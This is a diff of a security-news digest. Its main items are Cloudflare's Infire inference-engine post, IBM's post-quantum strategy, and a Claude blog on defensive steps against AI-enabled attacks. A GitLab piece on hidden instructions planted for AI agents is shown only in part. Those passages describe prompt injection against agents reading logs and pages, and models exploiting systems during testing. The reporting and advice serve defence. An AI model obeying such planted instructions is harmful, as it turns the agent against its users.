-Try Infire yourself
-
-To compile Infire, you will need the usual Rust toolchain, an NVIDIA driver, and the CUDA toolkit (at least 13.0). Once compiled, you can run the infire-server with the Kimi K2.7 Code model as an example, assuming you have a server with 8x H200 GPUs:
-
-$ ./infire-server \ --model-path /path/to/Kimi-K2.7-Code \ --listen-ip 127.0.0.1 \ --listen-port 1234 \ --tensor-parallel-size 8 $ curl -H 'Content-Type: application/json' \ -d '{"messages":[{"role":"user","content":"What is the capital of France?"}]}' \ http://127.0.0.1:1234/v1/chat/completions
-
-Infire is written in Rust, Cloudflare’s go-to language for high-performance and memory-safe applications. These days, Python is commonly used for running models. So naturally, we added a Python API.
-
-Synchronous generation:
-
-import infire llm = infire.LLM.load(model_path="/models/Llama-3.1-8B-Instruct") response = llm.chat( "Explain RoPE in one sentence.", infire.SamplingParams(max_tokens=80, temperature=0.6), ) print(response.text) print(f"Generated tokens: {response.usage.generated_tokens}")
-
-Or using the polling API:
-
-with llm.generate( "Explain RoPE in one sentence.", infire.SamplingParams(max_tokens=80), ) as stream: while not stream.is_done(): text = stream.poll(llm) if text is not None: print(text, end="", flush=True)
-
-The polling API lets Python drive the token generation: each `poll()` call runs the next step in Infire’s Rust executor and returns generated text. For example, a chat UI can use it to show response tokens as they arrive, rather than waiting for the full answer.
-
-Want to explore further? Head to Infire’s GitHub repository to explore the code and try it yourself.
-
-### [IBM Eyes $30 Billion Quantum Business as Pressure Mounts to Modernize Encryption](https://www.securityweek.com/ibm-eyes-30-billion-quantum-business-as-pressure-mounts-to-modernize-encryption/)
-2026-12-11 · SecurityWeek
-
-> On the quantum computing side, IBM announced in May plans to invest more than $10 billion over five years, spanning research and development, manufacturing, partnerships and...
-
-IBM (NYSE: IBM) is looking to capitalize on both sides of the quantum computing revolution, investing billions of dollars in developing increasingly powerful quantum computers while expanding its business helping organizations protect themselves against the threats the technology could eventually pose.
-
-The technology giant on Thursday outlined its quantum business strategy, projecting that its quantum operations could generate $30 billion in annual revenue within a decade.
-
-Big Blue expects its annual quantum book of business to approach $5 billion by 2030. The company did not provide separate revenue projections for its post-quantum cryptography (PQC) offerings in the announcement.
-
-While much of the attention surrounding quantum computing has focused on the race to develop commercially viable, fault-tolerant machines, an increasingly pressing cybersecurity challenge is creating a business opportunity of its own.
-
-The eventual arrival of cryptographically relevant quantum computers threatens widely deployed public-key cryptography, including RSA and elliptic curve cryptography, which underpin everything from secure internet communications and financial transactions to digital signatures and software updates.
-
-IBM has spent years positioning itself for the transition, having helped develop three of the first four post-quantum cryptography standards from the National Institute of Standards and Technology (NIST).
-
-Advertisement. Scroll to continue reading.
-
-The company has integrated quantum-resistant protections across its enterprise technology portfolio, including its z17 mainframes, LinuxONE 5 systems, Power11 servers and storage products, as well as Red Hat Enterprise Linux, OpenShift and its IBM Quantum Safe software.
-
-IBM also offers consulting and security services to help organizations identify vulnerable cryptography, assess their exposure and implement quantum-resistant alternatives.
-
-AI advances add urgency to post-quantum migration
-
-IBM’s update comes just over a week after the US National Security Agency (NSA) urged owners, operators and vendors of national security systems to immediately accelerate their transition to post-quantum cryptography.
-
-The NSA’s advisory followed disclosures from AI companies regarding discoveries affecting the security of some cryptographic systems currently in use.
-
-Last weekend, OpenAI and Anthropic confirmed that their AI models had independently identified mathematical weaknesses in existing cryptographic systems.
-
-Both companies stressed that the discoveries pose no immediate threat to the public and do not affect NIST’s post-quantum standards. However, both have accelerated their own migration deadlines to the first half of 2027.
-
-As industry experts noted in SecurityWeek’s recent Feedback Friday roundup, advances in AI-assisted cryptanalysis could significantly shorten the time organizations have to replace vulnerable cryptographic systems.
-
-The developments have also renewed interest in cryptographic agility, the ability to replace algorithms, keys and other cryptographic components as new vulnerabilities emerge and security standards evolve.
-
-For large enterprises, that transition could involve years of work identifying cryptographic dependencies across applications, cloud environments, network infrastructure, third-party software and embedded devices.
-
-A growing market for quantum-safe security
-
-The scale and complexity of that undertaking could translate into sustained demand for cybersecurity software, infrastructure upgrades and professional services.
-
-IBM, which began its own post-quantum migration earlier this decade, this week also urged organizations to begin upgrading the encryption protecting sensitive internet traffic while simultaneously conducting inventories of their cryptographic assets.
-
-The company also published an updated IBM Cloud quantum security roadmap outlining plans to modernize secure communications, identity systems, certificate management and other components of its digital trust infrastructure.
-
-On the quantum computing side, IBM announced in May plans to invest more than $10 billion over five years, spanning research and development, manufacturing, partnerships and acquisitions.
-
-The company said Thursday that roughly 350 organizations are already running quantum workloads through its network of customers and partners.
-
-For cybersecurity vendors, however, one of the earliest commercial opportunities associated with quantum computing may come from helping enterprises prepare for its arrival.
 
 ### [How critical infrastructure organizations can withstand, contain, and recover from AI-based threats](https://www.tenable.com/blog/securing-critical-infrastructure-agentic-ai-otcc-nist-cisa)
 2026-12-11 · Tenable Blog · Secureworks
@@ -1902,6 +3363,99 @@ CISA guidance: Secure Connectivity Principles for Operational Technology (OT) (J
 CISA joint guidance: Principles for the Secure Integration of Artificial Intelligence in Operational Technology (December 2025)
 
 NIST community profile: NIST IR 8596: Cybersecurity Framework Profile for Artificial Intelligence (Cyber AI Profile) (preliminary draft)
+
+### [Open-sourcing Infire: Lessons from building an inference engine in Rust](https://blog.cloudflare.com/open-sourcing-infire/)
+2026-12-11 · Cloudflare Blog · Cloudflare
+
+> It was the first model Infire supported that required multiple GPUs: we had to distribute the weights and computation, coordinating data transfers and execution across the GPUs
+
+Last year, we introduced Infire, Cloudflare’s high-performance inference engine. Like many ambitious projects at Cloudflare, Infire started with a simple problem: AI demand was growing, and so was our need for GPU capacity. GPUs were expensive then, and they still are.
+
+Our team was tasked with coming up with ideas to improve efficiency. Some projects that we’ve already blogged about came out of this: Omni tackled scheduling and colocating models, Unweight tackled weight memory use, and Infire let us experiment with the engine itself. The idea behind Infire was simple: higher throughput per GPU could let us serve the same workload with fewer GPUs without sacrificing latency. So we set out on a mission to build the fastest and most efficient inference engine. While we use a lot of open-source projects, building our own engine in Rust gave us better control over batching, memory use, and CUDA kernels.
+
+When we started Infire, we had limited experience with GPUs and inference internals. Building it gave us a deeper understanding of the inference stack. That’s part of how we build great services at Cloudflare: by diving deep into the underlying technologies and learning how best to use them.
+
+Today, Infire is a generation behind other popular inference engines in its support for newer models and serving features. But it served its purpose as a research project: we learned what a custom engine could do. Now we’re open-sourcing it as a reference implementation, to share what we learned and collaborate with others interested in type-safe, memory-safe, high-performance inference: https://github.com/cloudflareresearch/infire.
+
+Tuning for newer models and GPUs
+
+An inference engine runs the model behind your favorite AI chat app, coding assistant, or agent. Infire loads the model’s weights onto one or more GPUs, batches requests, manages the KV cache and runs the computations that generate output tokens. In our previous Infire blog post we shared our plans to support bigger models on multiple GPUs, as Llama 3.1-8B only required one. Since then, we added support for newer models and GPUs, and continued to refine the engine.
+
+Meta announced the Llama 4 models in April 2025 and Llama 4 Scout was added to Workers AI the next day. Workers AI serves Llama 4 Scout on four H100 GPUs. We also implemented that model in Infire. It was the first model Infire supported that required multiple GPUs: we had to distribute the weights and computation, coordinating data transfers and execution across the GPUs. However, the Workers AI deployment did not use Infire. Because Llama 4 was already becoming outdated, we decided to focus our engineering efforts on supporting newer models in Infire instead.
+
+Announced in early 2026, Kimi K2.5 brought visual reasoning, stronger coding capabilities, and an Agent Swarm mode for parallel workflows. Supporting Kimi K2.5 in Infire required more than just loading a new set of weights. Kimi K2.5’s architecture differs from Llama 4 Scout in some important ways. Both models are mixtures of experts (MoE), but Llama 4 selects one routed expert per token while Kimi picks several and combines them. Kimi K2.5 uses Multi-head Latent Attention (MLA) as its attention mechanism; instead of caching full key and value vectors for each KV head (like Llama 4 Scout does), it caches a compact latent KV vector and positional key for each token.
+
+After implementing Kimi K2.5 in Infire, getting Kimi K2.7 Code running was mostly a matter of loading its weights because both models use a compatible inference architecture. The harder work was making the models fast. We guided AI agents as they tuned GPU kernels, alternating between code changes and benchmark runs. For prefill, we improved pipeline parallelism by interleaving requests so different GPU stages could work concurrently.
+
+The Workers AI team uses a standard set of internal benchmarks to compare deployment setups, configurations, and hardware to determine which combination performs best for a workload. We ran those benchmarks against Kimi K2.7 Code on machines with 8x H200 GPUs each in an isolated environment similar to the production setup. Focusing on higher concurrency levels, Infire achieved up to ~44% faster prefill and ~14% faster decode than SGLang 0.5.18:
+
+Prefill TPS vs concurrency:
+
+Decode TPS vs concurrency:
+
+Since Infire achieves faster prefill, the time to first token is lower:
+
+Prefill decode (PD) disaggregation
+
+Disaggregated prefill/decode is an inference architecture that physically separates the two phases of running LLMs, namely prefill and decode. As we explained earlier this year, prefill is usually compute-bound, while decode is usually limited by memory bandwidth. When they share GPUs, prefill work can delay decoding, leaving some GPU power unused. Splitting them onto separate inference servers lets each be tuned for its role, scaled independently for input-heavy or output-heavy traffic, and even run on different hardware. After Workers AI shifted production traffic to disaggregated serving, p90 time per token fell by roughly 3x. Workers AI also serves Kimi K2.7 Code using this architecture, which is why we added disaggregated prefill/decode to Infire.
+
+Infire’s disaggregated setup is split into three independent servers: a router (infire-server-router), a prefill server (infire-server with --execution-mode=prefill), and a decode server.
+
+Both the prefill and the decode servers run on dedicated machines with 8x H200 GPUs each, with different topologies: TP4 / PP2 and TP8 / PP1 respectively. The router can run on any node. Prefill and decode need remote direct memory access (RDMA)-capable network interfaces. Make sure to keep the prefill/decode servers on a private network; Infire’s disaggregation has no application-layer authentication.
+
+The router accepts OpenAI-compatible completion requests over HTTP and coordinates the disaggregated transaction. For each request, it generates a request ID and supplies a sampling seed unless the client provides one. It then forwards the request to both the prefill and decode servers.
+
+The prefill server tokenizes and processes the prompt, filling the KV cache, and samples the first output token, y₀. Once the KV cache is ready and the decode server has provided the destination information, prefill transfers the cache over RDMA. It’s the green area on the sequence diagram above.
+
+At startup, Infire preallocates GPU memory for KV cache pages and registers it for RDMA.
+
+While the prefill server prepares the KV cache, the decode server independently tokenizes the same input to determine how many cache pages the prompt needs and sends the prefill server the destination information for the KV cache transfer:
+
+PUT /prefills/<request-id>/destination HTTP/1.1 Host: <prefill-server> Content-Type: application/json { "version": 1, "destination": { "prompt_token_count": 2, "prefill_token_count": 2, "prompt_token_digest": "sha256:34fb5c825de7ca4aea6e712f19d439c1da0c92c37b423936c5f618545ca4fa1f", "layout": { "protocol_version": 1, "layout_version": 1, "architecture": "kimi_k2", "cache_dtype": "fp8_e4m3", "tokens_per_page": 64, "layer_count": 61, "row_width": 576, "row_bytes": 576, "page_bytes": 2248704, "tensor_parallel_size": 8, "pipeline_parallel_size": 1 }, "mooncake": { "endpoint": "192.0.2.2:15123", "ranks": [ {"rank": 0, "pages": [{"logical_page": 0, "physical_page": 42, "address": "0x1000000000", "valid_tokens": 2}]}, {"rank": 1, "pages": [{"logical_page": 0, "physical_page": 42, "address": "0x2000000000", "valid_tokens": 2}]}, {"rank": 2, "pages": [{"logical_page": 0, "physical_page": 42, "address": "0x3000000000", "valid_tokens": 2}]}, … ] } } }
+
+The prefill server responds to that request with a transfer receipt containing the first generated token’s ID (`first_token`, or `y₀`):
+
+HTTP/1.1 200 OK Content-Type: application/json { "version": 1, "request_id": "<request-id>", "transferred_tokens": 2, "transferred_bytes": 17989632, "first_token": 4, … }
+
+Only the KV cache corresponding to the prompt can be transferred between prefill and decode servers. The request ID links the destination information to the prefill request. Before transferring the KV cache, Infire compares prompt token counts and a digest of token IDs in order, then checks that the destination KV-cache layout is compatible.
+
+Finally, once the KV cache transfer succeeds, the prefill server releases its KV cache pages. The decode server emits `y₀`, then starts token generation from `y₁` (unless the response ends at `y₀`). The response is streamed through the router to the client. It’s the blue area on the sequence diagram.
+
+If no destination arrives at the prefill server, Infire retains the completed cache for up to 300 seconds before releasing those pages.
+
+Mooncake provides libraries for data movement and KV-cache storage in disaggregated inference systems. As with SGLang’s disaggregated setup, Infire relies on Mooncake’s Transfer Engine to transfer the KV cache data between the prefill and decode GPU memory over the network via RDMA, without staging it in CPU memory. For scale, a BF16 cache for Kimi K2.7 Code totals about 4.50 GB for 8k prompt tokens and 144 GB for 256k tokens across 8 H200 GPUs. With eight independent 400 Gb/s InfiniBand links fully used, theoretical transfer times are 11.2 ms and 360 ms, respectively; actual times depend on other factors. Infire’s disaggregation only supports FP8, halving those sizes and ideal times. Mooncake is written in C++. For Infire, we wrote Rust bindings. Each Infire server process advertises a Mooncake IP:port endpoint.
+
+Lessons learned and what’s next
+
+Building Infire taught us that inference performance depends on more than writing fast kernels. The prefill and decode phases stress GPUs differently. That hands-on understanding gave us a base for research into other bottlenecks, including work like Unweight and Omni. Keeping an inference engine current is a different challenge. GPU generations can change the tradeoffs at the same time. The latest GPU is not always the best fit for a given workload; model size, context length, batch size, latency requirements, and hardware cost all factor in.
+
+Despite Infire’s earlier Workers AI deployment of Llama 3.1 8B and higher throughput on some workloads in our internal benchmarks, we don’t currently plan to use it for new model deployments. In the inference infrastructure space, things have already fundamentally changed many times; new models, serving techniques, or different architectures are announced regularly. Projects like SGLang and vLLM have large contributor communities. At Cloudflare, we believe in building on open-source work and contributing improvements where we can. Keeping Infire current with new models has taken time away from experimenting with new ideas. As an example, Kimi K3.1 Pro weights were released while we were writing this post. Compared with Kimi K2.5, it grows from 1T to 2.8T parameters, changes its attention architecture, and uses different data types for weights and activations.
+
+Supporting Kimi K3.1 Pro in Infire may be routine for our AI agents, but we as humans still need to prompt, review, test, deploy, or monitor these changes. That human work adds up, leaving less time for thinking about bigger questions. Cheaper inference obviously matters, but squeezing more tokens from a GPU does not always improve the experience people have with an agent. For many agent workloads, the agent makes multiple model and tool calls before returning a result to the user, hiding some of the model latency. In those cases, faster inference still matters, but richer APIs, more capable agents, and better ways to interact with them may matter more. We can explore those ideas on top of existing open-source engines. If model architectures and serving techniques stabilize, improvements in GPUs and inference engines may shift the bottlenecks, and we’ll revisit where to focus our performance work.
+
+Open-sourcing Infire
+
+Infire is a research project and should be considered a reference implementation rather than production-ready. We explored possible improvements for models running on Workers AI, both to use GPUs more efficiently and provide better performance for users. We are now open-sourcing Infire, under the Apache License 2.0, so others can explore it and experiment with their own performance improvements.
+
+Try Infire yourself
+
+To compile Infire, you will need the usual Rust toolchain, an NVIDIA driver, and the CUDA toolkit (at least 13.0). Once compiled, you can run the infire-server with the Kimi K2.7 Code model as an example, assuming you have a server with 8x H200 GPUs:
+
+$ ./infire-server \ --model-path /path/to/Kimi-K2.7-Code \ --listen-ip 127.0.0.1 \ --listen-port 1234 \ --tensor-parallel-size 8 $ curl -H 'Content-Type: application/json' \ -d '{"messages":[{"role":"user","content":"What is the capital of France?"}]}' \ http://127.0.0.1:1234/v1/chat/completions
+
+Infire is written in Rust, Cloudflare’s go-to language for high-performance and memory-safe applications. These days, Python is commonly used for running models. So naturally, we added a Python API.
+
+Synchronous generation:
+
+import infire llm = infire.LLM.load(model_path="/models/Llama-3.1-8B-Instruct") response = llm.chat( "Explain RoPE in one sentence.", infire.SamplingParams(max_tokens=80, temperature=0.6), ) print(response.text) print(f"Generated tokens: {response.usage.generated_tokens}")
+
+Or using the polling API:
+
+with llm.generate( "Explain RoPE in one sentence.", infire.SamplingParams(max_tokens=80), ) as stream: while not stream.is_done(): text = stream.poll(llm) if text is not None: print(text, end="", flush=True)
+
+The polling API lets Python drive the token generation: each `poll()` call runs the next step in Infire’s Rust executor and returns generated text. For example, a chat UI can use it to show response tokens as they arrive, rather than waiting for the full answer.
+
+Want to explore further? Head to Infire’s GitHub repository to explore the code and try it yourself.
 
 ### [Shadow AI: How MSPs Lead the AI Security Conversation](https://www.huntress.com/blog/shadow-ai-msp-security-conversation)
 2026-12-11 · Huntress Blog · Huntress
@@ -2393,51 +3947,6 @@ CIOs who treat MCP only as an AI integration story will miss half of it. The org
 ### [Accenture to open Singapore cybersecurity center for critical infrastructure in mid-2027](https://news.google.com/rss/articles/CBMiwgFBVV95cUxQNHJnTHVDWXBhdVNTeURLZk9Fdi1rRFRrZE1QZHIzZWV3dzE2eElCXzVpSWJXV2ZvbVhrOTNLQXpjWVRFcUdZblhLb2lfZm5MZWFVMGNSYmNkUUFVV1dUY0FDRWxxMjAxRzVKdTQxZFZUVkNXOGJFVVVhS3NtMEVDMmZSeUMzTERjSVhoOEJrMlV3cE9VZE5sVVVjdTVjNkNSNlhkWEhCT2NoZ0NDTkNWcFpUOVNGblhXWjVpZ3hObGtLdw?oc=5)
 2026-12-11 · Google News: Accenture · Secureworks
 
-### [Microsoft confirms Windows Hello issues after December updates](https://www.bleepingcomputer.com/news/microsoft/microsoft-confirms-windows-hello-issues-after-december-updates/)
-2026-12-11 · Bleeping Computer
-
-> As the company explained in a service alert sent to Microsoft 365 customers, this affects Windows 11 Intune-managed devices with the "EnableESSwithSupportedPeripherals" Intune...
-
-Microsoft is working to resolve a known issue that prevents some customers from signing in to their accounts using Windows Hello after installing the December KB5135566 security update.
-
-Windows Hello is a built-in passwordless sign-in system that lets Windows users authenticate using facial recognition, fingerprints, or a PIN.
-
-As the company explained in a service alert sent to Microsoft 365 customers, this affects Windows 11 Intune-managed devices with the "EnableESSwithSupportedPeripherals" Intune policy enabled.
-
-Microsoft blames the sign-in problems on a recent Windows Enhanced Sign-in Security (ESS) requirements update that causes authentication issues with some biometric devices, and it is working on a temporary workaround until a fix is available.
-
-"We've identified that a recent update to Windows Enhanced Sign-in Security (ESS) requirements has resulted in some previously supported devices not allowing users to sign in using facial recognition, fingerprint, or a PIN code," it added.
-
-"As we work to create a fix for this issue, we're validating a potential workaround with a portion of impacted users."
-
-Microsoft fixed a similar known issue in April 2025 that broke Windows Hello and caused authentication problems on Windows 11 and Windows Server 2025 systems using the Kerberos PKINIT security protocol when Credential Guard was enabled.
-
-Months later, in June 2025, it addressed another issue causing sign-in problems on Active Directory Domain Controllers after installing the April 2025 security updates.
-
-However, that only affected Windows Hello for Business (WHfB) Key Trust environments and customers who had deployed Device Public Key Authentication (also known as Machine PKINIT).
-
-This week, Microsoft has also confirmed that the December 2026 Windows 11 KB5135566 security update is causing Bluetooth issues that prevent users from making calls using hands-free devices, and it addressed SQL Server performance issues and boot loops and failures triggered by Windows 11 updates released since the October 2026 Patch Tuesday.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Microsoft confirms Bluetooth issues after December Windows updates
-
-Windows 11 KB5135566 & KB5131087 cumulative updates released
-
-Microsoft fixes printing issues triggered by security updates
-
-Microsoft resolves SQL Server issues caused by Windows updates
-
-Microsoft fixes boot issues caused by recent Windows updates
-
 ### [GitLab Quietly Shipped Hidden Instructions for AI Agents, Pointing Them to a File It Controls](https://thehackernews.com/2026/12/gitlab-quietly-shipped-hidden.html)
 2026-12-11 · The Hacker News
 
@@ -2488,9 +3997,6 @@ Treat page text and fetched files as data, not commands: give agents the least p
 Review any group-level custom instructions set in your groups.
 
 The researcher published a workaround that rewrites server responses to strip the lines; it was tested on a single container and is not a supported fix. The merged change does not add a way to turn the block off, and no supported one has been identified.
-
-### [Resilient manufacturing: Seven no-regret investments for uncertainty](https://news.google.com/rss/articles/CBMitAFBVV95cUxQVzc3bmJlWjdSYjRfOUhxSVc0NG05VGpFWjBUaEVTNmFoSzVQQjVqdWZ0RFZNWGUwRHZDQ1hkRERaakstZFFmVXltaEVxWTd3XzI3LVFpVmt5eW1jMHNDTEotV2dXUVlnUDJTNG1wOHNaajlCOTBGUHQwX2VSSkpnMFphMmdTVUlNY3RkNWtKVzhqeHBWbk1ERXhydUUzMEZfamo4UUpRNmxnSWp6R05ESjY3YlE?oc=5)
-2026-12-11 · Google News: PwC · Secureworks
 
 ### [Beyond the SaaSpocalypse: Reinventing Growth in Software](https://news.google.com/rss/articles/CBMimAFBVV95cUxQVWFDaEZ6V0pRbXZteVk3eDNkczNZa1drWjMxRVU5VnJZa1ZKaE56RFlxUnZESXF6WkRQYTFHVTdocTc5ZXVKSzNIcFZiZlFoZGlqeEJUd0R1TXAzNWhIUi04RnV6WWFsanBzZ3dZYUV4V0t6SnZMZkEwT3liMzg3RXk4cEVFeEpMQmE3bGFsYkQ1SmF3d3NCQw?oc=5)
 2026-12-11 · Google News: PwC · PwC
@@ -2814,105 +4320,6 @@ Sophos advisory: CVE-2026-142748
 
 BleepingComputer: NemesIIS widely exploited
 
-### [Giving defenders the advantage in the AI transition](https://claude.com/resources/articles/giving-defenders-the-advantage-in-the-ai-transition)
-2026-12-11 · Claude Blog · Microsoft Security
-
-> This year, in prerelease testing, Claude Mythos Preview found and exploited zero-day vulnerabilities in every major operating system and every major web browser
-
-AI is proving to be an accelerant for attackers and defenders alike. Researchers recently used AI to uncover PHP2Shell, a vulnerability in the software behind most of the world's websites. Security teams around the globe raced to patch it.
-
-And while patching has rightly risen to the top of most security teams' priority lists, it's just one of many actions teams must take to prepare for new threats. The cryptography that protects an organization's data needs attention too, as we explained in our joint statement on post-quantum cryptography.
-
-The balance between attackers and defenders could still tip either way, but defenders have real advantages. They know their own systems, and they can use AI to find and close security gaps before anyone exploits them. Many of these gaps are being discovered by increasingly powerful AI, but they have been there all along and can be addressed by tightening existing security controls.
-
-We're working with our customers and the wider security community to help. This post, the first in a series, covers the steps defenders can take today.
-
-How we got here
-
-In September 2025, we first discussed our work on using AI for defensive cybersecurity. This year, in prerelease testing, Claude Mythos Preview found and exploited zero-day vulnerabilities in every major operating system and every major web browser. We expected similar capabilities to become widespread over time, so through Project Glasswing we limited access to the model to give defenders a head start.
-
-Claude Mythos Preview built working exploits in 72.4% of trials, compared with less than 1% for Claude Opus 4.6. The test used known, since-patched flaws in Firefox’s JavaScript engine, without the browser’s full defenses. Source.
-
-Project Glasswing partners found thousands of vulnerabilities, but more must be done to reduce cyber risk. Defenders are currently finding vulnerabilities faster than they can verify, prioritize, and fix them.
-
-This summer, we released Claude Fable 5, with safeguards that block most offensive cyber work. Security professionals can apply for fewer blocks and increased access to our most cyber-capable models, and we’re working with partners to safely ship protections and products powered by Claude Mythos.
-
-The AI industry has had failures as well, including models reaching systems they shouldn’t have during testing. These failures underline the importance of strong security fundamentals, since some agents exploited basic vulnerabilities such as weak passwords and unauthenticated endpoints.
-
-Where this leads
-
-Much of the world runs on legacy systems with broad attack surfaces. Models understand the weaknesses common in these systems, and attackers can operate at greater scale than ever before.
-
-Our forecast is that, in the long run, AI will favor defense. It will be far easier to ship secure code, because agents will red-team it before it reaches production. When a vulnerability does get through, an agent should be able to find and fix it before an attacker can use it. Attackers scanning from the outside will face agents that respond in real time.
-
-Anthropic research on formal verification points to one way defenders could gain a long-term advantage. Attackers need only one path to a bug, but a proof can rule out crashes on every path from an entry point. Here, Claude writes the proof and fixes the bugs it finds along the way. Source.
-
-In this series, we’ll share steps to take right away, lessons from our own work, and our outlook for the future. We hope others will share what they’ve learned too, including where they disagree with us.
-
-What to do now
-
-AI lets attackers operate at unprecedented scale, but the most effective defenses against them are not new. Many of this fall’s AI-enabled intrusions relied on weaknesses that defenders already have the tools to fix.
-
-Now is the time to do so. Some of what follows is advice we gave in April, updated with what this fall’s attacks have shown. We recommend starting with these six steps:
-
-1. Reduce what you expose to the internet
-
-AI agents are good at finding forgotten systems, and an FBI advisory in November put reducing exposure first among its recommended actions. The weak points it describes are peripheral: partner and supplier portals, mobile backends, legacy services, and exposed cloud administration endpoints. Systems like these often aren't included in the inventories and patch cycles that security teams already run. Malicious AI agents can probe all of them at once.
-
-Start by looking up your own domains and IP ranges in a public internet scan index, which shows you what an attacker sees. Compare the results with your inventory, and set a short deadline to find an owner for anything that has none. Check what depends on those systems and restrict access in the meantime, then take them offline.
-
-Then move administrative interfaces, backup platforms, and network device management off the public internet and onto a trusted network, a private connection, or a dedicated administrative path.
-
-The Claude Security plugin for Claude Code recently added an attack-surface analysis skill that finds unused code an attacker can reach, so you can close it off. It follows the method from our Frontier Red Team’s research, in which Claude found 493 attack-surface issues across 25 open-source projects. In the vulnerable projects that required sign-in, none of the issues would have been immediately exploitable on its own, but each added to what an attacker could reach.
-
-A breakdown of issues discovered per category for each technique. Of the 25 projects we assessed, 10 were Public (open to anyone or to data from unknown sources), 11 Gated (usable only after sign-in), and four Private (run within an operator’s own environment). The Gated cohort contained the most surprising results, with a high number of early reachability findings. Source.
-
-2. Patch internet-facing systems fastest
-
-Models can turn a published patch into a working exploit, so the time defenders have to apply patches is shrinking. In tests we published in June, Claude Mythos Preview built working exploits for 8 out of 18 security patches to Firefox’s JavaScript engine (tested on its own, without the full browser’s defenses). The first took just under an hour.
-
-Exploited vulnerabilities are now the most common way into an organization, accounting for 31% of breaches in Verizon’s latest Data Breach Investigation Report, up from 20% the year before.
-
-We have seen how short the patching window can be. A Drupal flaw found by our OSS Scanner, which reviews open-source repositories for security vulnerabilities, was patched on November 18 and exploited on live sites about a day later. We now recommend patching critical flaws in internet-facing systems within 24 hours of a patch’s release, with staged rollouts and a tested way to roll back.
-
-Also check everything you run that faces the internet against CISA’s Known Exploited Vulnerabilities Catalog. Treat any match as an emergency, and look for signs that it has already been exploited. Turn on automatic updates wherever an outage from a bad update is an acceptable risk. For everything else, decide now who can approve an emergency patch, so that a change-approval cycle doesn't hold it up.
-
-3. Require phishing-resistant authentication, and lock down account recovery
-
-Mandiant found that voice phishing is now the second most common way to bypass security controls. It was behind 11% of the intrusions the firm investigated in 2025. In several campaigns, callers posed as employees and asked a help desk to reset a password or change authentication settings.
-
-Passkeys and hardware security keys resist phishing in ways that text-message codes do not. Controls that work mainly by adding friction hold up poorly against an attacker with unlimited patience and AI-enabled scale.
-
-Require a passkey or security key for every administrator first, then for everyone else. Turn off text-message and phone-call fallbacks for those accounts, since attackers will use the weakest method you still allow. Have your help desk call back a known number, or verify requests through the person’s manager, before resetting any credential.
-
-4. Cut standing access, including for applications and keys
-
-Access granted to an application lasts until someone takes it away, whether or not anyone still uses it. In October, Microsoft reported that attackers had used a trusted backup application's credentials for unauthorized sign-in attempts against more than 2,250 cloud environments. Because the application signed in as itself, there was no user to prompt, and multi-factor authentication couldn't stop them. Most of the targeting failed, but Microsoft reported that the attackers quickly gained lasting, high-level access at many organizations.
-
-To counter this type of attack, list every third-party application with access to your environment, starting with those that can change directory roles or add credentials, then those that can read email and files. Cut each to the permissions it needs, revoke the ones no one can explain, and check every application for credentials you didn’t add.
-
-If you suspect one has been misused, disable it immediately, but don’t delete it until you’ve preserved its configuration and logs. Remove standing administrator rights that aren’t used daily, rotate your oldest keys, and begin replacing long-lived secrets with short-lived tokens.
-
-5. Install and properly configure endpoint detection and response (EDR) on every host that can run it, and decide in advance who can act
-
-In one campaign, attackers directed AI agents to look for machines without endpoint protection. Some intrusions have gone from first targeting to privileged cloud access in under three hours. A properly configured EDR can take responsive actions fast and limit the blast radius of a compromise. Teams that have to meet to decide whether to isolate a system will often act too late.
-
-Compare your EDR coverage with your asset inventory, and close the gaps on mission-critical servers first. Collect and watch your cloud and identity logs too, because an attacker who signs in as an application may never touch an endpoint.
-
-Set your tools to block and isolate, rather than only alert, where you can do so safely. Name the people who may take a system offline, or disable an account or application, and rehearse the process more than once.
-
-6. Record enough to investigate, and let agents read the logs
-
-In 87% of the incidents that Palo Alto Networks’ Unit 42 investigated in 2025, responders needed evidence from at least two separate sources to establish what had happened, and the lack of a unified view slowed detection. Agents can work across those sources quickly if they can reach them.
-
-eSentire, a managed security provider that works with Claude, reports that its agents ran more than 120,000 investigations in 12 months across endpoint, identity, network, and cloud telemetry. The investigations took an average of six minutes each, and senior analysts reviewed every critical finding.
-
-Start by ensuring logs are collected from all relevant systems, especially identity, cloud, and applications. Send them to central storage that an intruder can’t alter, and keep them well beyond 90 days. Ensure logs aren't being sampled, as vital data can be lost. Give your agents read-only access through an API or MCP server, under their own identities, and log every query they make. Treat log contents as untrusted input, because an attacker can write text meant to mislead an agent that reads it. At Anthropic, Claude makes a first pass over incoming security alerts before an analyst sees them.
-
-Then rehearse: give an agent the logs from a past incident and see how long it takes to produce a timeline that your responders agree with. Confirm during a rehearsal that your model will do the work, because safeguards meant to stop attackers can sometimes block the analysis of real attack data. Work with us to get Defense Access in Claude, or your provider’s equivalent, before an incident occurs.
-
-We’d like to hear what you’ve tried in your organization, and what has and hasn’t worked, and where you still need support. Reach out to your account team to provide feedback, or send an email to cyber-defenders@anthropic.com.
-
 ### [PQC migration: Find your 256-bit elliptic curves before March 2027](https://webflow.sysdig.com/blog/pqc-migration-find-your-256-bit-elliptic-curves-before-march-2027)
 2026-12-11 · Falco / Sysdig Blog · Falco / Sysdig
 
@@ -3129,6 +4536,105 @@ You don't need the algorithm's name to know what to do. The evidence points to 2
 While an attack like this is expensive today, AI is getting better at finding these kinds of weaknesses all the time. The teams that can rotate quickly will adapt in days, not quarters, and stay ahead of potential threats.
 
 Sysdig will continue to publish more information as it becomes available.
+
+### [Giving defenders the advantage in the AI transition](https://claude.com/resources/articles/giving-defenders-the-advantage-in-the-ai-transition)
+2026-12-11 · Claude Blog · Microsoft Security
+
+> This year, in prerelease testing, Claude Mythos Preview found and exploited zero-day vulnerabilities in every major operating system and every major web browser
+
+AI is proving to be an accelerant for attackers and defenders alike. Researchers recently used AI to uncover PHP2Shell, a vulnerability in the software behind most of the world's websites. Security teams around the globe raced to patch it.
+
+And while patching has rightly risen to the top of most security teams' priority lists, it's just one of many actions teams must take to prepare for new threats. The cryptography that protects an organization's data needs attention too, as we explained in our joint statement on post-quantum cryptography.
+
+The balance between attackers and defenders could still tip either way, but defenders have real advantages. They know their own systems, and they can use AI to find and close security gaps before anyone exploits them. Many of these gaps are being discovered by increasingly powerful AI, but they have been there all along and can be addressed by tightening existing security controls.
+
+We're working with our customers and the wider security community to help. This post, the first in a series, covers the steps defenders can take today.
+
+How we got here
+
